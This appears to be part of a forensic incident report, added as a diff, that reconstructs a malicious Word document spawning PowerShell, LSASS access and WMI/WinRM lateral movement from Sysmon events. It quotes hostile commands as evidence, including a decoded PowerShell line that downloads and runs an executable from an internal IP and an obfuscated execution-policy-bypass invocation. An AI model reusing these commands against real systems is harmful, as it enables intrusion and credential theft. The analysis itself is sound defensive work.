@@ -1,0 +1,673 @@
+3. Total Observations
+
+3.1 Word Document and Malware Execution on TIGER-PC
+
+The investigation shows that "WINWORD.EXE" started "cmd.exe" when the user "TIGER-PC\tiger" opened the document "hello.docx".
+
+The command started PowerShell with the execution policy bypass option and an encoded command.
+
+After decoding the PowerShell command, it was found that PowerShell downloaded a file named "myLove.exe" from:
+
+"http://192.168.56.4/myLove.exe"
+
+The file was saved to:
+
+"C:\Users\tiger\AppData\Local\Temp\myLove.exe"
+
+PowerShell then started the downloaded file.
+
+A process creation event confirms that "myLove.exe" ran from this location. It was recorded with PID "2228", and its parent process was PowerShell PID "2040". The process ran under the user "TIGER-PC\tiger" with High integrity.
+
+The recorded MD5 hash is:
+
+"A9B9581F5F7F0869915F9C6023F2F0AA"
+
+These events show the following sequence:
+
+"WINWORD.EXE → cmd.exe → powershell.exe → myLove.exe"
+
+In simple terms, Word started a command prompt, which started PowerShell. PowerShell downloaded "myLove.exe" and ran it.
+
+3.2 LSASS Access and Credential Theft
+
+The investigation shows that "myLove.exe" (PID "2228") targeted the LSASS process (PID "496") on TIGER-PC.
+
+Two Sysmon Process CreateRemoteThread events identify "myLove.exe" as the source process and "lsass.exe" as the target process. Both events confirm that "myLove.exe" created a remote thread inside LSASS. They record different thread IDs but the same start address, "0x00740000".
+
+This is important because LSASS handles Windows logon and authentication information. Creating remote threads inside LSASS is suspicious and shows that "myLove.exe" was actively interacting with a process that stores authentication-related data.
+
+The CreateRemoteThread event headers contain "User=SYSTEM". However, the process creation event for PID "2228" identifies its actual process user as "TIGER-PC\tiger" and its integrity level as High. The event header alone does not establish that "myLove.exe" was running as SYSTEM.
+
+Another Sysmon ProcessAccess event confirms that a process accessed "lsass.exe" with the permission value "0x1010".
+
+This value includes:
+
+- "PROCESS_VM_READ" ("0x0010"): allows a process to read another process's memory.
+- "PROCESS_QUERY_LIMITED_INFORMATION" ("0x1000"): allows a process to query limited information about another process.
+
+The ProcessAccess event also contains a call trace with the following Windows modules:
+
+- "ntdll.dll"
+- "KERNELBASE.dll"
+- "kernel32.dll"
+
+The trace also contains several "UNKNOWN" addresses. These are unresolved addresses, not identified function names. The call trace shows the modules and addresses involved in the access, but it does not tell us the exact function that performed the memory read.
+
+The ProcessAccess event does not contain the source process name or PID. Therefore, we cannot directly identify its source as "myLove.exe". However, the two CreateRemoteThread events already confirm that "myLove.exe" targeted LSASS, while the ProcessAccess event confirms additional access to the same process with memory-read permission. Together, these events show a clear attempt to interact with LSASS and read its memory.
+
+Attack assessment: "myLove.exe" targeted LSASS to access authentication-related information. The memory-read permission supports the conclusion that the attacker was attempting to obtain credentials stored in LSASS. Credential theft is the likely objective of this activity.
+
+The later findings on MachineA and MachineB show the same "myLove.exe" executable running on other systems through remote Windows management. This connects the LSASS activity to a wider attack scenario in which the attacker likely attempted to obtain credentials and use remote access to reach additional machines.
+
+The available events do not prove that credentials were successfully extracted or that the credentials used on the other systems came from LSASS. However, the LSASS access and the later remote execution activity strongly support this attack scenario.
+
+3.3 Remote Execution and Possible Lateral Movement on MachineA and MachineB
+
+The investigation found suspicious activity on both MachineA and MachineB. The events show PowerShell script files being created through "wsmprovhost.exe", followed by the execution of "myLove.exe" with "WmiPrvSE.exe" as its parent process.
+
+PowerShell script creation
+
+On MachineA, "wsmprovhost.exe" (PID "3600") created the following file:
+
+"C:\Users\tiger\AppData\Local\Temp\lqlzzkt0.3ur.ps1"
+
+On MachineB, "wsmprovhost.exe" (PID "2544") created:
+
+"C:\Users\tiger\AppData\Local\Temp\jt2naxq0.rvl.ps1"
+
+"wsmprovhost.exe" is used by Windows Remote Management (WinRM). Its presence in both file-creation events shows that remote Windows management was involved in creating these PowerShell script files.
+
+The events confirm file creation, but do not show the contents of the scripts or confirm that they were executed.
+
+Execution of myLove.exe on both systems
+
+The investigation also found "myLove.exe" running from the Windows System32 directory on both machines.
+
+On MachineA:
+
+- Process: "myLove.exe"
+- PID: "1924"
+- Parent process: "WmiPrvSE.exe" (PID "1184")
+- User: "MACHINEA\tiger"
+- Location: "C:\Windows\System32\myLove.exe"
+
+On MachineB:
+
+- Process: "myLove.exe"
+- PID: "3656"
+- Parent process: "WmiPrvSE.exe" (PID "1664")
+- User: "MACHINEB\tiger"
+- Location: "C:\Windows\System32\myLove.exe"
+
+Both executable instances have the same SHA1 hash:
+
+"AFF54E9B7F56D6A4C918795592D3413CD2BF1579"
+
+They also have the same IMPHASH:
+
+"481F47BBB2C9C21E108D65F52B04C448"
+
+The matching hashes confirm that the same executable was running on both systems. In addition, both process creation events identify "WmiPrvSE.exe" as the parent process.
+
+"WmiPrvSE.exe" is part of Windows Management Instrumentation (WMI). Its appearance as the parent process indicates that WMI was involved in starting "myLove.exe" on both machines.
+
+Attack assessment:
+
+The events point to the attacker using remote Windows management to reach MachineA and MachineB.
+
+The likely scenario is that the attacker first gained access to TIGER-PC and attempted to obtain authentication information from LSASS. The attacker then used remote management mechanisms to access other systems:
+
+1. PowerShell script files were created through WinRM on MachineA and MachineB.
+2. WMI was involved in starting "myLove.exe" on both systems.
+3. The same executable was found running on both machines, confirmed by matching SHA1 and IMPHASH values.
+
+This is strong evidence of suspicious remote execution and supports a lateral movement scenario.
+
+The use of WinRM and WMI suggests that the attacker used Windows remote-management features instead of simply copying and manually starting the executable on each machine.
+
+The available events do not identify the original system that initiated these remote actions. They also do not show the exact authentication method or prove that credentials obtained from LSASS were used to access MachineA and MachineB. The accounts are named "tiger" on all three systems, but this alone does not prove they are the same account.
+
+3.4 Other Events Found During the Investigation
+
+The payload also contains some events that are not directly connected to the main activity described above.
+
+Service installation – anqibt
+
+A Sysmon Process Create event shows that "cmd.exe" (PID "3552") ran under "NT AUTHORITY\SYSTEM". Its parent process was "services.exe" (PID "488").
+
+The command was:
+
+"cmd.exe /c echo anqibt > \\.\pipe\anqibt"
+
+A Windows System event also confirms that a service named "anqibt" was installed.
+
+The service was configured as a user-mode service, with demand start enabled and "LocalSystem" as its service account.
+
+These two events are related because both contain the name "anqibt". They confirm that the service was installed and that a command wrote the same name to a named pipe. The available events do not show what the service was used for.
+
+Named-pipe command – xgefyo
+
+Another Sysmon Process Create event shows that "cmd.exe" (PID "2736") ran under "NT AUTHORITY\SYSTEM". Its parent process was also "services.exe" (PID "488").
+
+The command was:
+
+"cmd.exe /c echo xgefyo > \\.\pipe\xgefyo"
+
+This command writes the text "xgefyo" to a named pipe.
+
+There is no matching service installation event for "xgefyo" in the available payload. Its purpose is therefore unknown, and it cannot be directly connected to the "anqibt" service.
+
+Additional PowerShell process
+
+Another event shows PowerShell (PID "2004") started by "explorer.exe" (PID "2480") on TIGER-PC.
+
+The process ran under "TIGER-PC\tiger".
+
+Its recorded MD5 hash is:
+
+"EB32C070E658937AA9FA9F3AE629B2B8"
+
+This is a separate PowerShell process from the one that downloaded "myLove.exe". The event does not show a suspicious command or explain why this PowerShell process was started.
+
+Calculator execution
+
+A process creation event shows "calc.exe" (PID "3528") started by "explorer.exe" (PID "2480") under the user "TIGER-PC\tiger".
+
+Its recorded MD5 hash is:
+
+"60B7C0FEAD45F2066E5B805A91F4F0FC"
+
+This looks like normal desktop activity. No connection to the suspicious activity was found in the available event.
+
+3.5 Overall Findings
+
+The investigation shows that a Word document started PowerShell, which downloaded and ran "myLove.exe" on TIGER-PC.
+
+The executable then created two remote threads inside LSASS. A separate ProcessAccess event confirms that a process accessed LSASS with permission to read its memory. These findings show that LSASS was targeted, with credential theft as the likely objective.
+
+The investigation also found the same "myLove.exe" executable running on MachineA and MachineB. PowerShell script files were created through WinRM, and WMI was involved in starting the executable on both systems.
+
+Together, these findings support an attack scenario in which the attacker used a malicious document to run malware, attempted to access credentials through LSASS, and then used remote Windows management to run the same malware on other systems. This indicates possible lateral movement.
+
+The available events do not confirm successful credential extraction or prove that stolen credentials were used for the remote access. However, the combined evidence strongly supports the described attack scenario.
+
+The "anqibt" service, "xgefyo" named-pipe command, additional PowerShell process, and Calculator process remain separate observations because the available events do not establish a direct connection to the main activity.
+
+4. Timeline Construction
+
+Event 1 – Command Prompt Started by Microsoft Word
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC.example.com
+Record Number: 74849
+Process Image: "C:\Windows\System32\cmd.exe"
+Process ID: Not provided in payload
+Command Line:
+
+cmd.exe /c powershell.exe -ExecuTionPolicy ByPass ^-^e^Nco^De KABOAGUAdwAtAE8AYg=
+
+Current Directory: "C:\Users\tiger\Desktop\"
+User: "tiger-PC\tiger"
+MD5: "AD7B9C14083B52BC532FBA5948342B98"
+
+Parent Process Image:
+"C:\Program Files\Microsoft Office\Office16\WINWORD.EXE"
+
+Parent Command Line:
+
+"C:\Program Files\Microsoft Office\Office16\WINWORD.EXE" /n "C:\Users\tiger\Desktop\hello.docx" /o "u"
+
+Analysis:
+
+Microsoft Word opened "hello.docx" and started "cmd.exe". The command prompt then launched PowerShell with an execution policy bypass and an encoded command.
+
+This connects the Word document to the PowerShell activity seen in Event 2.
+
+Event 2 – PowerShell Download Command
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC
+Process Image: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+Process ID: Not provided in payload
+Command Line: Encoded PowerShell command using "-ExecutionPolicy Bypass" and "-EncodedCommand"
+Current Directory: "C:\Users\tiger\Desktop\"
+Parent Process Image: "C:\Windows\System32\cmd.exe"
+User: Not provided in payload
+Logon ID: Not provided in payload
+Integrity Level: Not provided in payload
+Hashes: Not provided in payload
+
+Decoded Command:
+
+(New-Object System.Net.WebClient).DownloadFile('http://192.168.56.4/myLove.exe', "C:\Users\tiger\AppData\Local\Temp\myLove.exe"); Start-Process "C:\Users\tiger\AppData\Local\Temp\myLove.exe"
+
+Analysis:
+
+The PowerShell command downloads "myLove.exe" from "192.168.56.4" and saves it in the user's Temp directory. It then starts the downloaded executable.
+
+This shows that PowerShell was used to download and execute the file. Event 3 confirms that "myLove.exe" started on TIGER-PC.
+
+Event 3 – myLove.exe Execution
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC.example.com
+Record Number: 74884
+Process Name: "myLove.exe"
+Process ID: 2228
+Process GUID: Not provided in payload
+Image:
+"C:\Users\tiger\AppData\Local\Temp\myLove.exe"
+
+Command Line:
+
+"C:\Users\tiger\AppData\Local\Temp\myLove.exe"
+
+Current Directory: "C:\Users\tiger\Desktop\"
+User: "tiger-PC\tiger"
+Logon ID: "0x2591a"
+Terminal Session ID: 1
+Integrity Level: High
+MD5: "A9B9581F5F7F0869915F9C6023F2F0AA"
+
+Parent Process ID: 2040
+Parent Process Image:
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+
+Parent Command Line: Not provided in payload.
+
+Analysis:
+
+This event confirms that "myLove.exe" was executed from the user's Temp directory. Its parent process was PowerShell, connecting it to the download command in Event 2.
+
+The process ran under "tiger-PC\tiger" with High integrity. High integrity means the process was elevated; it does not mean that it was running as SYSTEM.
+
+Event 4 – Command Prompt Writing to a Named Pipe
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC.example.com
+Record Number: 74960
+Process Name: "cmd.exe"
+Process ID: 3552
+Image: "C:\Windows\System32\cmd.exe"
+
+Command Line:
+
+cmd.exe /c echo anqibt > \\.\pipe\anqibt
+
+Current Directory: "C:\Windows\system32\"
+User: "NT AUTHORITY\SYSTEM"
+Logon ID: "0x3e7"
+Terminal Session ID: 0
+Integrity Level: System
+MD5: "AD7B9C14083B52BC532FBA5948342B98"
+
+Parent Process ID: 488
+Parent Process Image: "C:\Windows\System32\services.exe"
+Parent Command Line: "C:\Windows\system32\services.exe"
+
+Analysis:
+
+The Windows Service Control Manager process, "services.exe", started a command prompt under the SYSTEM account. The command writes the text "anqibt" to a named pipe called "\\.\pipe\anqibt".
+
+Event 5 records the installation of a service with the same name and command. These two events are directly related.
+
+Event 5 – Service Installation
+
+Event ID: 7045 – Service Control Manager
+Computer: TIGER-PC.example.com
+Record Number: 3967
+Event Source: Service Control Manager
+User: "tiger"
+Domain: "tiger-PC"
+
+Service Name: "anqibt"
+Service File Name:
+
+cmd.exe /c echo anqibt > \\.\pipe\anqibt
+
+Service Type: User mode service
+Service Start Type: Demand start
+Service Account: LocalSystem
+
+Analysis:
+
+A service named "anqibt" was installed on TIGER-PC. Its service command matches the command executed by "cmd.exe" in Event 4.
+
+The matching service name and command connect these events. The service was configured to run under LocalSystem and use demand start.
+
+The payload confirms service installation, but it does not show what originally requested the installation or establish a direct connection to "myLove.exe".
+
+Event 6 – Another Command Prompt Writing to a Named Pipe
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC.example.com
+Record Number: 74360
+Process Name: "cmd.exe"
+Process ID: 2736
+Image: "C:\Windows\System32\cmd.exe"
+
+Command Line:
+
+cmd.exe /c echo xgefyo > \\.\pipe\xgefyo
+
+Current Directory: "C:\Windows\system32\"
+User: "NT AUTHORITY\SYSTEM"
+Logon ID: "0x3e7"
+Terminal Session ID: 0
+Integrity Level: System
+MD5: "AD7B9C14083B52BC532FBA5948342B98"
+
+Parent Process ID: 488
+Parent Process Image: "C:\Windows\System32\services.exe"
+Parent Command Line: "C:\Windows\system32\services.exe"
+
+Analysis:
+
+The "services.exe" process started another command prompt under SYSTEM. This command writes "xgefyo" to a named pipe called "\\.\pipe\xgefyo".
+
+The activity is similar to Event 4, but it uses a different pipe name. The provided payload does not contain a matching service-installation event for "xgefyo", so its purpose cannot be confirmed from this event alone.
+
+Event 7 – Remote Thread Created Inside LSASS
+
+Event ID: 8 – CreateRemoteThread
+Computer: TIGER-PC.example.com
+Record Number: 75018
+Source Process GUID: "{40B85BEC-4852-5C33-0000-00100AA11200}"
+Source Process ID: 2228
+Source Image:
+"C:\Users\tiger\AppData\Local\Temp\myLove.exe"
+
+Target Process GUID: "{40B85BEC-3BD8-5C33-0000-00107F690000}"
+Target Process ID: 496
+Target Image: "C:\Windows\System32\lsass.exe"
+
+New Thread ID: 2940
+Start Address: "0x00740000"
+Start Module: No module name provided
+User in Event Header: "SYSTEM"
+Domain in Event Header: "NT AUTHORITY"
+
+Analysis:
+
+This event shows that "myLove.exe" (PID 2228) created a remote thread inside "lsass.exe" (PID 496).
+
+LSASS manages Windows authentication data. Creating a remote thread inside LSASS is suspicious because it can be used to run code inside a process that handles authentication information.
+
+This activity supports the finding that "myLove.exe" targeted LSASS. Credential access is a likely objective.
+
+The event header shows SYSTEM, but it does not establish that "myLove.exe" itself was running as SYSTEM. Event 3 identifies its user as "tiger-PC\tiger".
+
+The Start Module field is empty, so the payload does not identify a module containing the thread's start address.
+
+Event 8 – Second Remote Thread Created Inside LSASS
+
+Event ID: 8 – CreateRemoteThread
+Computer: TIGER-PC.example.com
+Record Number: 75017
+Source Process GUID: "{40B85BEC-4852-5C33-0000-00100AA11200}"
+Source Process ID: 2228
+Source Image:
+"C:\Users\tiger\AppData\Local\Temp\myLove.exe"
+
+Target Process GUID: "{40B85BEC-3BD8-5C33-0000-00107F690000}"
+Target Process ID: 496
+Target Image: "C:\Windows\System32\lsass.exe"
+
+New Thread ID: 2312
+Start Address: "0x00740000"
+Start Module: No module name provided
+User in Event Header: "SYSTEM"
+Domain in Event Header: "NT AUTHORITY"
+
+Analysis:
+
+This event records another remote thread created by the same "myLove.exe" process inside the same LSASS process.
+
+The source and target process IDs, process GUIDs, images, and start address match Event 7. The thread ID is different, confirming that this is a separate thread event.
+
+Together, Events 7 and 8 show repeated remote-thread activity from "myLove.exe" into LSASS. This strengthens the finding that LSASS was being targeted.
+
+Event 9 – Process Access to LSASS
+
+Event ID: 10 – ProcessAccess
+Computer: TIGER-PC
+Originating Computer: TIGER-PC
+Record Number: 24631
+Target Image: "C:\Windows\system32\lsass.exe"
+Source Process Image: Not provided in payload
+Source Process ID: Not provided in payload
+Granted Access: "0x1010"
+
+Granted Access Breakdown:
+
+- "0x0010" – PROCESS_VM_READ: permission to read memory from the target process.
+- "0x1000" – PROCESS_QUERY_LIMITED_INFORMATION: permission to query limited information about the target process.
+
+Call Trace:
+
+C:\Windows\SYSTEM32\ntdll.dll+45d94
+C:\Windows\system32\KERNELBASE.dll+b3a2
+UNKNOWN(00F818E1)
+UNKNOWN(00F81B7D)
+UNKNOWN(00F81E5E)
+UNKNOWN(00F82AD8)
+UNKNOWN(00F619C5)
+UNKNOWN(00F615A1)
+UNKNOWN(00F61A37)
+UNKNOWN(00F614D9)
+UNKNOWN(008B7486)
+UNKNOWN(008B73A0)
+UNKNOWN(008B78A3)
+C:\Windows\system32\kernel32.dll+53c45
+C:\Windows\SYSTEM32\ntdll.dll+637f5
+C:\Windows\SYSTEM32\ntdll.dll+637c8
+
+User in Event Header: "SYSTEM"
+Domain in Event Header: "NT AUTHORITY"
+
+Analysis:
+
+This event confirms that a process accessed LSASS and requested permission to read its memory. The granted access value "0x1010" includes memory-read permission.
+
+The call trace contains Windows system modules and several unresolved addresses. The UNKNOWN entries do not identify the exact functions being executed.
+
+The payload does not provide the source process name or PID. Therefore, this access cannot be directly attributed to "myLove.exe".
+
+However, when investigated alongside Events 7 and 8, it adds further evidence of suspicious access to LSASS. The combined LSASS activity supports credential theft as a likely objective, but these events do not prove that credentials were successfully extracted.
+
+Event 10 – PowerShell Started by Windows Explorer
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC.example.com
+Record Number: 74465
+Process Name: "powershell.exe"
+Process ID: 2004
+Image:
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+
+Command Line:
+
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+
+Current Directory: "C:\Users\tiger\"
+User: "tiger-PC\tiger"
+Logon ID: "0x2591a"
+Terminal Session ID: 1
+Integrity Level: High
+MD5: "EB32C070E658937AA9FA9F3AE629B2B8"
+
+Parent Process ID: 2480
+Parent Process Image: "C:\Windows\explorer.exe"
+Parent Command Line: "C:\Windows\Explorer.EXE"
+
+Analysis:
+
+This event shows that Windows Explorer started another PowerShell process under the user account "tiger-PC\tiger".
+
+The command line contains no additional instructions, download command, or encoded payload. The event does not provide a direct connection between this PowerShell process and the earlier PowerShell activity in Events 1 and 2.
+
+It should therefore be treated as a separate PowerShell execution unless other evidence connects it to the main activity.
+
+Event 11 – PowerShell Script File Created on MachineA
+
+Event ID: 11 – FileCreate
+Computer: MachineA
+Record Number: 60392
+Process GUID: "{40B85BEC-46D8-5C33-0000-001098C7F700}"
+Process ID: 3600
+Process Image: "C:\Windows\system32\wsmprovhost.exe"
+
+Target Filename:
+
+C:\Users\tiger\AppData\Local\Temp\lqlzzkt0.3ur.ps1
+
+User in Event Header: "SYSTEM"
+Domain in Event Header: "NT AUTHORITY"
+
+Analysis:
+
+The "wsmprovhost.exe" process created a PowerShell script file in the Temp directory of MachineA.
+
+"wsmprovhost.exe" is associated with Windows Remote Management. Its involvement, along with the creation of a PowerShell script in a user directory, supports suspicious remote-management activity on MachineA.
+
+This event confirms that the script file was created. It does not confirm that the script was executed or reveal its contents.
+
+Event 12 – PowerShell Script File Created on MachineB
+
+Event ID: 11 – FileCreate
+Computer: MachineB
+Record Number: 24612
+Process GUID: "{40B85BEC-46D8-5C33-0000-00106D3D1E00}"
+Process ID: 2544
+Process Image: "C:\Windows\system32\wsmprovhost.exe"
+
+Target Filename:
+
+C:\Users\tiger\AppData\Local\Temp\jt2naxq0.rvl.ps1
+
+User in Event Header: "SYSTEM"
+Domain in Event Header: "NT AUTHORITY"
+
+Analysis:
+
+The "wsmprovhost.exe" process also created a PowerShell script file in the Temp directory on MachineB.
+
+This is similar to Event 11, but the activity occurred on a different computer and created a different script file.
+
+The two events show suspicious script-file creation through processes associated with Windows Remote Management on both MachineA and MachineB. The contents and execution of these scripts are not provided.
+
+Event 13 – myLove.exe Executed on MachineB
+
+Event ID: 1 – Process Create
+Computer: MachineB
+Record Number: 24615
+Process Name: "myLove.exe"
+Process ID: 3656
+Image: "C:\Windows\System32\myLove.exe"
+
+Command Line:
+
+myLove.exe
+
+Current Directory: "C:\Windows\system32\"
+User: "MACHINEB\tiger"
+Logon ID: "0x1e395d"
+Terminal Session ID: 0
+Integrity Level: High
+
+SHA1:
+"AFF54E9B7F56D6A4C918795592D3413CD2BF1579"
+
+IMPHASH:
+"481F47BBB2C9C21E108D65F52B04C448"
+
+Parent Process ID: 1664
+Parent Process Image: "C:\Windows\System32\wbem\WmiPrvSE.exe"
+
+Parent Command Line:
+
+C:\Windows\system32\wbem\wmiprvse.exe -secured -Embedding
+
+Analysis:
+
+This event confirms that "myLove.exe" was executed on MachineB from the Windows System32 directory.
+
+Its parent process was "WmiPrvSE.exe", which is associated with Windows Management Instrumentation (WMI). The process was running under "MACHINEB\tiger" with High integrity.
+
+The SHA1 and IMPHASH values identify the executable and can be compared with the same file found on MachineA.
+
+The use of WMI as the parent process, together with the suspicious script-file activity in Event 12, supports the conclusion that remote management was used to execute the malware on MachineB.
+
+Event 14 – myLove.exe Executed on MachineA
+
+Event ID: 1 – Process Create
+Computer: MachineA
+Record Number: 60395
+Process Name: "myLove.exe"
+Process ID: 1924
+Image: "C:\Windows\System32\myLove.exe"
+
+Command Line:
+
+myLove.exe
+
+Current Directory: "C:\Windows\system32\"
+User: "MACHINEA\tiger"
+Logon ID: "0xf7c386"
+Terminal Session ID: 0
+Integrity Level: High
+
+SHA1:
+"AFF54E9B7F56D6A4C918795592D3413CD2BF1579"
+
+IMPHASH:
+"481F47BBB2C9C21E108D65F52B04C448"
+
+Parent Process ID: 1184
+Parent Process Image: "C:\Windows\System32\wbem\WmiPrvSE.exe"
+
+Parent Command Line:
+
+C:\Windows\system32\wbem\wmiprvse.exe -secured -Embedding
+
+Analysis:
+
+This event confirms that "myLove.exe" was also executed on MachineA from the Windows System32 directory.
+
+Its parent process was "WmiPrvSE.exe", matching the parent process seen in Event 13 on MachineB.
+
+The SHA1 and IMPHASH values are identical to those recorded for "myLove.exe" on MachineB. This confirms that both computers executed files with matching recorded hashes.
+
+When investigated alongside Event 11, this supports suspicious remote execution activity on MachineA.
+
+Event 15 – Calculator Started by Windows Explorer
+
+Event ID: 1 – Process Create
+Computer: TIGER-PC.example.com
+Record Number: 73323
+Process Name: "calc.exe"
+Process ID: 3528
+Image: "C:\Windows\System32\calc.exe"
+
+Command Line:
+
+"C:\Windows\system32\calc.exe"
+
+Current Directory:
+"C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Accessories\"
+
+User: "tiger-PC\tiger"
+Logon ID: "0x2591a"
+Terminal Session ID: 1
+Integrity Level: High
+MD5: "60B7C0FEAD45F2066E5B805A91F4F0FC"
+
+Parent Process ID: 2480
+Parent Process Image: "C:\Windows\explorer.exe"
+Parent Command Line: "C:\Windows\Explorer.EXE"
+
+Analysis:
+
+This event shows that Windows Explorer started Calculator under the user account "tiger-PC\tiger".
+
+The process path and parent process are consistent with normal desktop activity. No suspicious command or connection to the main malware activity is visible in this payload.
